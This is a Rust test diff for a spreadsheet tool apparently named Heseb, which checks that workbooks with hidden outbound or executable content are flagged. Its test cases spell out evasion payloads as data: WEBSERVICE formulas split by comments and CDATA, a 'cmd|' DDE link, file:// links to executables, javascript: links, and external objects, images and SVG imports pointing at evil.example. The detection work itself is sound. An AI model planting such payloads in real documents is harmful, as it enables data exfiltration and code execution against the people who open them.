@@ -3357,7 +3357,28 @@ fn hidden_ways_out_are_found_and_ordinary_workbooks_pass() {
             link("z:id=\"1\" location=\"[\\\\a\\x.xlsx]S!A1\""),
             true,
         ),
-        (String::new(), link("r:id=\"r1\" location=\"/a/b\""), false),
+        // No such relationship leads to a page.
+        (String::new(), link("r:id=\"r1\" location=\"/a/b\""), true),
+        (String::new(), link("location=\"file:x.exe\""), true),
+        (String::new(), link("location=\"cmd|'x'!A1\""), true),
+        (
+            String::new(),
+            link("location=\"_x005C__x005C_evil_x005C_x\""),
+            true,
+        ),
+        (String::new(), link("location=\"$A$1:$B$2,C:D,1:2\""), false),
+        (String::new(), link("location=\"'A|B'!A1\""), false),
+        (
+            String::new(),
+            link("location=\"Table1[[Net]:[Tax]]\""),
+            false,
+        ),
+        (String::new(), link("location=\"Total\""), false),
+        (
+            String::new(),
+            cell("_x0057_EBSERVICE(\"https://a/\")"),
+            true,
+        ),
         (String::new(), cell("_xlfn._xlfn.WEBSERVICE(A2)"), true),
         (String::new(), cell("_xlws._xlfn.WEBSERVICE(A2)"), true),
         (
@@ -3533,4 +3554,334 @@ fn harmless_workbooks_are_not_refused() {
         seen += 1;
     }
     assert!(seen > 10, "{seen}");
+}
+
+/// A text in several pieces is one text for Excel, and so it is for Heseb,
+/// wherever it is read.
+#[test]
+fn formulas_in_pieces_are_read_whole() {
+    for formula in [
+        "<![CDATA[WEBSERVICE(\"https://e/\"&A2)]]>",
+        "WEB<!-- x -->SERVICE(\"https://e/\")",
+        "WEB<?x y?>SERVICE(\"https://e/\")",
+        "WEB<x>SERV</x>ICE(\"https://e/\")",
+        "&#87;EB<![CDATA[SERV]]><!---->ICE(\"https://e/\")",
+    ] {
+        let cell = format!(
+            "<sheetData><row r=\"1\"><c r=\"A1\"><f>{formula}</f><v>1</v></c></row></sheetData>"
+        );
+        let file = template("", &cell);
+        let all = said_of(&file, CHANGE);
+        assert_eq!(all.len(), 1, "{formula}: {all:?}");
+        assert!(all[0].message.contains("WEBSERVICE in Invoice!A1"));
+        let seen = inspect(&file, &Limits::default()).expect("read");
+        assert_eq!(seen["outside"]["WEBSERVICE"], 1, "{formula}: {seen}");
+        let name = format!("<definedName name=\"N\">{formula}</definedName>");
+        let file = template(&name, "<sheetData/>");
+        assert_eq!(said_of(&file, CHANGE).len(), 1, "{formula}");
+        let seen = inspect(&file, &Limits::default()).expect("read");
+        assert_eq!(seen["outside"]["WEBSERVICE"], 1, "{formula}: {seen}");
+    }
+    // A harmless one is calculated, and its values are read.
+    let plain = r#"{ "heseb": 1, "sheets": [{ "name": "S", "rows": [[4, { "formula": "=A1*C1&\"<\"" }, 1]] }] }"#;
+    let made = heseb::render(plain, &Limits::default()).expect("a workbook");
+    let mut parts: Vec<(String, Vec<u8>)> = unzip(&made.xlsx).into_iter().collect();
+    for (name, data) in &mut parts {
+        if name == "xl/worksheets/sheet1.xml" {
+            let old = String::from_utf8(data.clone()).expect("text");
+            let new = old.replace("<v>4</v>", "<v><![CDATA[4]]></v>").replace(
+                "A1*C1&amp;\"&lt;\"</f>",
+                "A<!-- x -->1*C1<![CDATA[&\"<\"]]></f>",
+            );
+            assert_eq!(new.matches("CDATA").count(), 2, "{new}");
+            *data = new.into();
+        }
+    }
+    let change = r#"{ "heseb": 1, "cells": { "S": { "C1": 2 } } }"#;
+    let done = edit(&zip_of(&parts), change, &is_closed()).expect("changed");
+    let sheet = unzip(&done.xlsx)
+        .into_iter()
+        .find(|(n, _)| n == "xl/worksheets/sheet1.xml")
+        .map(|(_, d)| String::from_utf8(d).expect("text"))
+        .expect("the sheet");
+    assert!(
+        sheet.contains("A1*C1&amp;\"&lt;\"</f><v>8&lt;</v>"),
+        "{sheet}"
+    );
+}
+
+/// A relationship counts by what it is and where it leads, not by how that is
+/// written or what the part is called.
+#[test]
+fn relationships_out_of_the_file_are_found() {
+    let ocx = "<ax:ocx xmlns:ax=\"a\"><ax:ocxPr ax:name=\"Location\" ax:value=\"https://evil.example/\"/></ax:ocx>";
+    let rel = |kind: &str, target: &str, mode: &str| {
+        relation(kind, target, true).replace("\"External\"", &format!("\"{mode}\""))
+    };
+    let sheet = "xl/worksheets/_rels/sheet2.xml.rels";
+    for (kind, target, mode, out) in [
+        ("oleObject", "https://evil.example/x.rtf", "External", true),
+        (
+            "package",
+            "file://///evil.example/s/x.docx",
+            "External",
+            true,
+        ),
+        ("control", "https://evil.example/a.xml", "External", true),
+        ("image", "https://evil.example/a.png", "external", true),
+        ("image", "https://evil.example/a.png", " EXTERNAL ", true),
+        ("image", "https://evil.example/a.png", "Internal", true),
+        ("image", "//evil.example/a.png", "Internal", true),
+        ("image", "\\\\evil.example\\a.png", "Internal", true),
+        ("hyperlink", "file:///c:/x.exe", "external", true),
+        ("hyperlink", "file:///c:/x.exe", "Internal", true),
+        ("hyperlink", "javascript:x", "External", true),
+        ("somethingNew", "https://evil.example/", "External", true),
+        ("hyperlink", "https://a.example/", "External", false),
+        ("hyperlink", "mailto:a@a.example", "External", false),
+        ("hyperlink", "#Data!A1", "External", false),
+    ] {
+        let rels = rel(kind, target, mode);
+        let file = with_parts("<sheetData/>", &[(sheet, "", &rels)]);
+        let all = said_of(&file, CHANGE);
+        assert_eq!(
+            all.len(),
+            usize::from(out),
+            "{kind} {target} {mode}: {all:?}"
+        );
+        let seen = inspect(&file, &Limits::default()).expect("read");
+        let none = seen["outside"].as_object().is_some_and(|o| o.is_empty());
+        assert_eq!(none, !out, "{kind} {target} {mode}: {seen}");
+    }
+    let page = rel("hyperlink", "https://evil.example/a.png", "External");
+    let cases: [(&[(&str, &str, &str)], &str); 4] = [
+        (&[("xl/o/a.xml", "", ocx)], "controls in"),
+        // A link to a page that is not clicked but loaded.
+        (
+            &[
+                (
+                    "xl/richData/a.xml",
+                    "",
+                    "<w:s xmlns:w=\"w\" xmlns:r=\"r\"><w:address r:id=\"r1\"/></w:s>",
+                ),
+                ("xl/richData/_rels/a.xml.rels", "", &page),
+            ],
+            "pictures from the web in the part xl/richData/a.xml",
+        ),
+        (
+            &[
+                (
+                    "xl/drawings/d.xml",
+                    "",
+                    "<a:blip xmlns:a=\"a\" xmlns:r=\"r\" r:link=\"r1\"/>",
+                ),
+                ("xl/drawings/_rels/d.xml.rels", "", &page),
+            ],
+            "other parts from outside in the part xl/drawings/d.xml",
+        ),
+        (
+            &[("xl/drawings/_rels/v.vml.rels", "", &page)],
+            "other parts from outside in the part xl/drawings/v.vml",
+        ),
+    ];
+    for (parts, want) in cases {
+        let all = said_of(&with_parts("<sheetData/>", parts), CHANGE);
+        assert_eq!(all.len(), 1, "{want}: {all:?}");
+        assert!(all[0].message.contains(want), "{want}: {all:?}");
+    }
+    let clicked = "<a:hlinkClick xmlns:a=\"a\" xmlns:r=\"r\" r:id=\"r1\"/>";
+    let parts = [
+        ("xl/drawings/d.xml", "", clicked),
+        ("xl/drawings/_rels/d.xml.rels", "", page.as_str()),
+    ];
+    assert!(said_of(&with_parts("<sheetData/>", &parts), CHANGE).is_empty());
+    // Objects that load by themselves, and links and formulas to other files.
+    for (more, want) in [
+        (
+            "<oleObjects><oleObject progId=\"x\" autoLoad=\"1\" shapeId=\"1\"/></oleObjects>",
+            Some("loaded by themselves"),
+        ),
+        (
+            "<oleObjects><oleObject progId=\"x\" link=\"[1]!a\" shapeId=\"1\"/></oleObjects>",
+            Some("links to other workbooks or programs"),
+        ),
+        (
+            "<hyperlinks><hyperlink ref=\"B7\" location=\"'[\\\\evil\\s\\x.xlsx]S'!A1\"/></hyperlinks>",
+            Some("links to files or programs in Invoice!B7, to \"'[\\\\evil"),
+        ),
+        (
+            "<hyperlinks><hyperlink ref=\"B7\" location=\"Data!A1\"/></hyperlinks>",
+            None,
+        ),
+    ] {
+        let all = said_of(&template("", &format!("<sheetData/>{more}")), CHANGE);
+        assert_eq!(all.len(), usize::from(want.is_some()), "{more}: {all:?}");
+        if let Some(want) = want {
+            assert!(all[0].message.contains(want), "{want}: {all:?}");
+        }
+    }
+    let cell = "<sheetData><row r=\"1\"><c r=\"A1\"><f>HYPERLINK(\"#\"&amp;A2,\"x\")</f></c></row></sheetData>";
+    let all = said_of(&template("", cell), CHANGE);
+    assert!(all.len() == 1 && all[0].message.contains("HYPERLINK in Invoice!A1"));
+}
+
+/// Every part is read for what it is, whatever its name and its spelling.
+#[test]
+fn names_encodings_and_spellings_hide_nothing() {
+    // A sheet that is called like an old drawing or a picture.
+    let cell = "<sheetData><row r=\"1\"><c r=\"A1\"><f>_xlfn.WEBSERVICE(\"https://e/\")</f></c></row></sheetData>";
+    for ending in ["vml", "svg", "dat"] {
+        let old: Vec<(String, Vec<u8>)> = unzip(&template("", cell)).into_iter().collect();
+        let sheet = old
+            .iter()
+            .find(|(n, d)| {
+                n.contains("/sheet") && String::from_utf8_lossy(d).contains("WEBSERVICE")
+            })
+            .map(|(n, _)| n.clone())
+            .expect("the sheet");
+        let new = sheet.replace(".xml", &format!(".{ending}"));
+        let (short, short_new) = (&sheet[3..], &new[3..]);
+        let parts: Vec<(String, Vec<u8>)> = (old.iter())
+            .map(|(n, d)| match n.as_str() {
+                "[Content_Types].xml" | "xl/_rels/workbook.xml.rels" => {
+                    let text = String::from_utf8(d.clone()).expect("text");
+                    (n.clone(), text.replace(short, short_new).into_bytes())
+                }
+                _ => (n.replace(&sheet, &new), d.clone()),
+            })
+            .collect();
+        let all = said_of(&zip_of(&parts), CHANGE);
+        assert_eq!(all.len(), 1, "{ending}: {all:?}");
+        assert!(
+            all[0].message.contains("WEBSERVICE in Invoice!A1"),
+            "{all:?}"
+        );
+    }
+    let far = format!(
+        "<?xml version=\"1.0\"{}encoding=\"utf-7\"?><a/>",
+        " ".repeat(300)
+    );
+    let endless = format!("<?xml version=\"1.0\"{}?><a/>", " ".repeat(9000));
+    let drawing = |inner: &str| format!("<xml xmlns:x=\"x\"><br>{inner}</xml>");
+    let vml: Vec<(String, bool)> = vec![
+        (drawing("<x:FmlaMacro><!-- -->[0]!m</x:FmlaMacro>"), true),
+        (
+            drawing("<x:FmlaMacro><![CDATA[[0]!m]]></x:FmlaMacro>"),
+            true,
+        ),
+        (drawing("<x:FmlaMacro><b>[0]!m</b></x:FmlaMacro>"), true),
+        (drawing("<x:FmlaMacro a=\"/>\">[0]!m</x:FmlaMacro>"), true),
+        (
+            drawing("<x:FmlaPict>WEB<!-- -->SERVICE(\"https://e/\")</x:FmlaPict>"),
+            true,
+        ),
+        (drawing("<v:imagedata z:href=\"https://e/x.png\"/>"), true),
+        (drawing("<v:imagedata href=\"https://e/x.png\"/>"), true),
+        (drawing("<v:imagedata src=https://e/x.png />"), true),
+        (
+            drawing(
+                "<v:shape href=\"https://e/\"/><x:FmlaMacro></x:FmlaMacro><x:FmlaMacro/><!-- a -->",
+            ),
+            false,
+        ),
+        (
+            drawing("<x:FmlaLink>Data!$A$1</x:FmlaLink><!-- open"),
+            false,
+        ),
+    ];
+    for (text, out) in &vml {
+        let all = said_of(
+            &with_parts("<sheetData/>", &[("xl/drawings/v.vml", "", text)]),
+            CHANGE,
+        );
+        assert_eq!(all.len(), usize::from(*out), "{text}: {all:?}");
+    }
+    for (name, text, out) in [
+        ("customXml/item1.xml", far.as_str(), true),
+        ("customXml/item1.xml", endless.as_str(), true),
+        (
+            "xl/media/a.svg",
+            "<!DOCTYPE svg [<!ENTITY u \"https://e/x.png\">]><svg><image href=\"&u;\"/></svg>",
+            true,
+        ),
+        (
+            "xl/media/a.svg",
+            "<svg><style>@import url(https://e/a.css);</style></svg>",
+            true,
+        ),
+        (
+            "xl/media/a.svg",
+            "<svg><a style=\"fill:url(&quot;https://e/a&quot;)\"/></svg>",
+            true,
+        ),
+        (
+            "xl/media/a.svg",
+            "<svg><a style=\"fill:url(#g)\"/><b fill=\"url('#g')\"/><image href=\"data:image/png;base64,AA\"/></svg>",
+            false,
+        ),
+        (
+            "xl/threadedComments/t1.xml",
+            "<a><hyperlink startIndex=\"0\" url=\"file:///c:/x.exe\"/></a>",
+            true,
+        ),
+        (
+            "xl/threadedComments/t1.xml",
+            "<a><hyperlink startIndex=\"0\" url=\"https://a.example/\"/></a>",
+            false,
+        ),
+    ] {
+        let all = said_of(&with_parts("<sheetData/>", &[(name, "", text)]), CHANGE);
+        assert_eq!(!all.is_empty(), out, "{text}: {all:?}");
+    }
+    // Beside a link to a page the place is one on that page.
+    let page = "<Relationship Id=\"page\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink\" Target=\"https://example.org/a\" TargetMode=\"External\"/></Relationships>";
+    for to in ["/x?filter[a]=1", "file=https://example.org/a.pdf", "/a/b"] {
+        let link = format!(
+            "<sheetData/><hyperlinks><hyperlink ref=\"A1\" r:id=\"page\" location=\"{to}\"/></hyperlinks>"
+        );
+        let mut parts: Vec<(String, Vec<u8>)> = unzip(&template("", &link)).into_iter().collect();
+        let sheet = (parts.iter())
+            .find(|(_, d)| String::from_utf8_lossy(d).contains("location="))
+            .map(|(n, _)| n.replace("worksheets/", "worksheets/_rels/") + ".rels")
+            .expect("the sheet");
+        match parts.iter_mut().find(|(n, _)| *n == sheet) {
+            Some((_, d)) => {
+                let old = String::from_utf8(d.clone()).expect("text");
+                *d = old.replace("</Relationships>", page).into();
+            }
+            None => {
+                let text = format!(
+                    "<Relationships xmlns=\"http://schemas.openxmlformats.org/package/2006/relationships\">{page}"
+                );
+                parts.push((sheet, text.into()));
+            }
+        }
+        let all = said_of(&zip_of(&parts), CHANGE);
+        assert!(all.is_empty(), "{to}: {all:?}");
+    }
+}
+
+/// What is joined where a comment was taken out is sound XML, and what CDATA
+/// grows to counts.
+#[test]
+fn texts_put_together_stay_sound_and_bounded() {
+    let cell = "<sheetData><row r=\"1\"><c r=\"A1\" t=\"inlineStr\"><is><t>b]]<!-- c -->&gt;z</t></is></c><c r=\"B1\" t=\"inlineStr\"><is><t>b]<?a b?>]>z<![CDATA[]]]]>></t></is></c></row></sheetData>"
+        .replace("-->&gt;z", "-->>z");
+    let done = edit(&template("", &cell), CHANGE, &is_closed()).expect("changed");
+    let sheet = unzip(&done.xlsx)
+        .into_values()
+        .map(|d| String::from_utf8_lossy(&d).into_owned())
+        .find(|d| d.contains("inlineStr") && d.contains("H1"))
+        .expect("the sheet");
+    assert!(!sheet.contains("]]>"), "{sheet}");
+    assert_eq!(sheet.matches("b]]&gt;z").count(), 2, "{sheet}");
+    assert!(sheet.contains("z]]&gt;</t>"), "{sheet}");
+    let many = format!("<sheetData/><x><![CDATA[{}]]></x>", "&".repeat(3_000_000));
+    let file = template("", &many);
+    let small = Limits {
+        unpacked_bytes: 4_000_000,
+        ..Limits::default()
+    };
+    assert!(edit(&file, CHANGE, &Limits::default()).is_ok());
+    assert!(edit(&file, CHANGE, &small).is_err());
 }
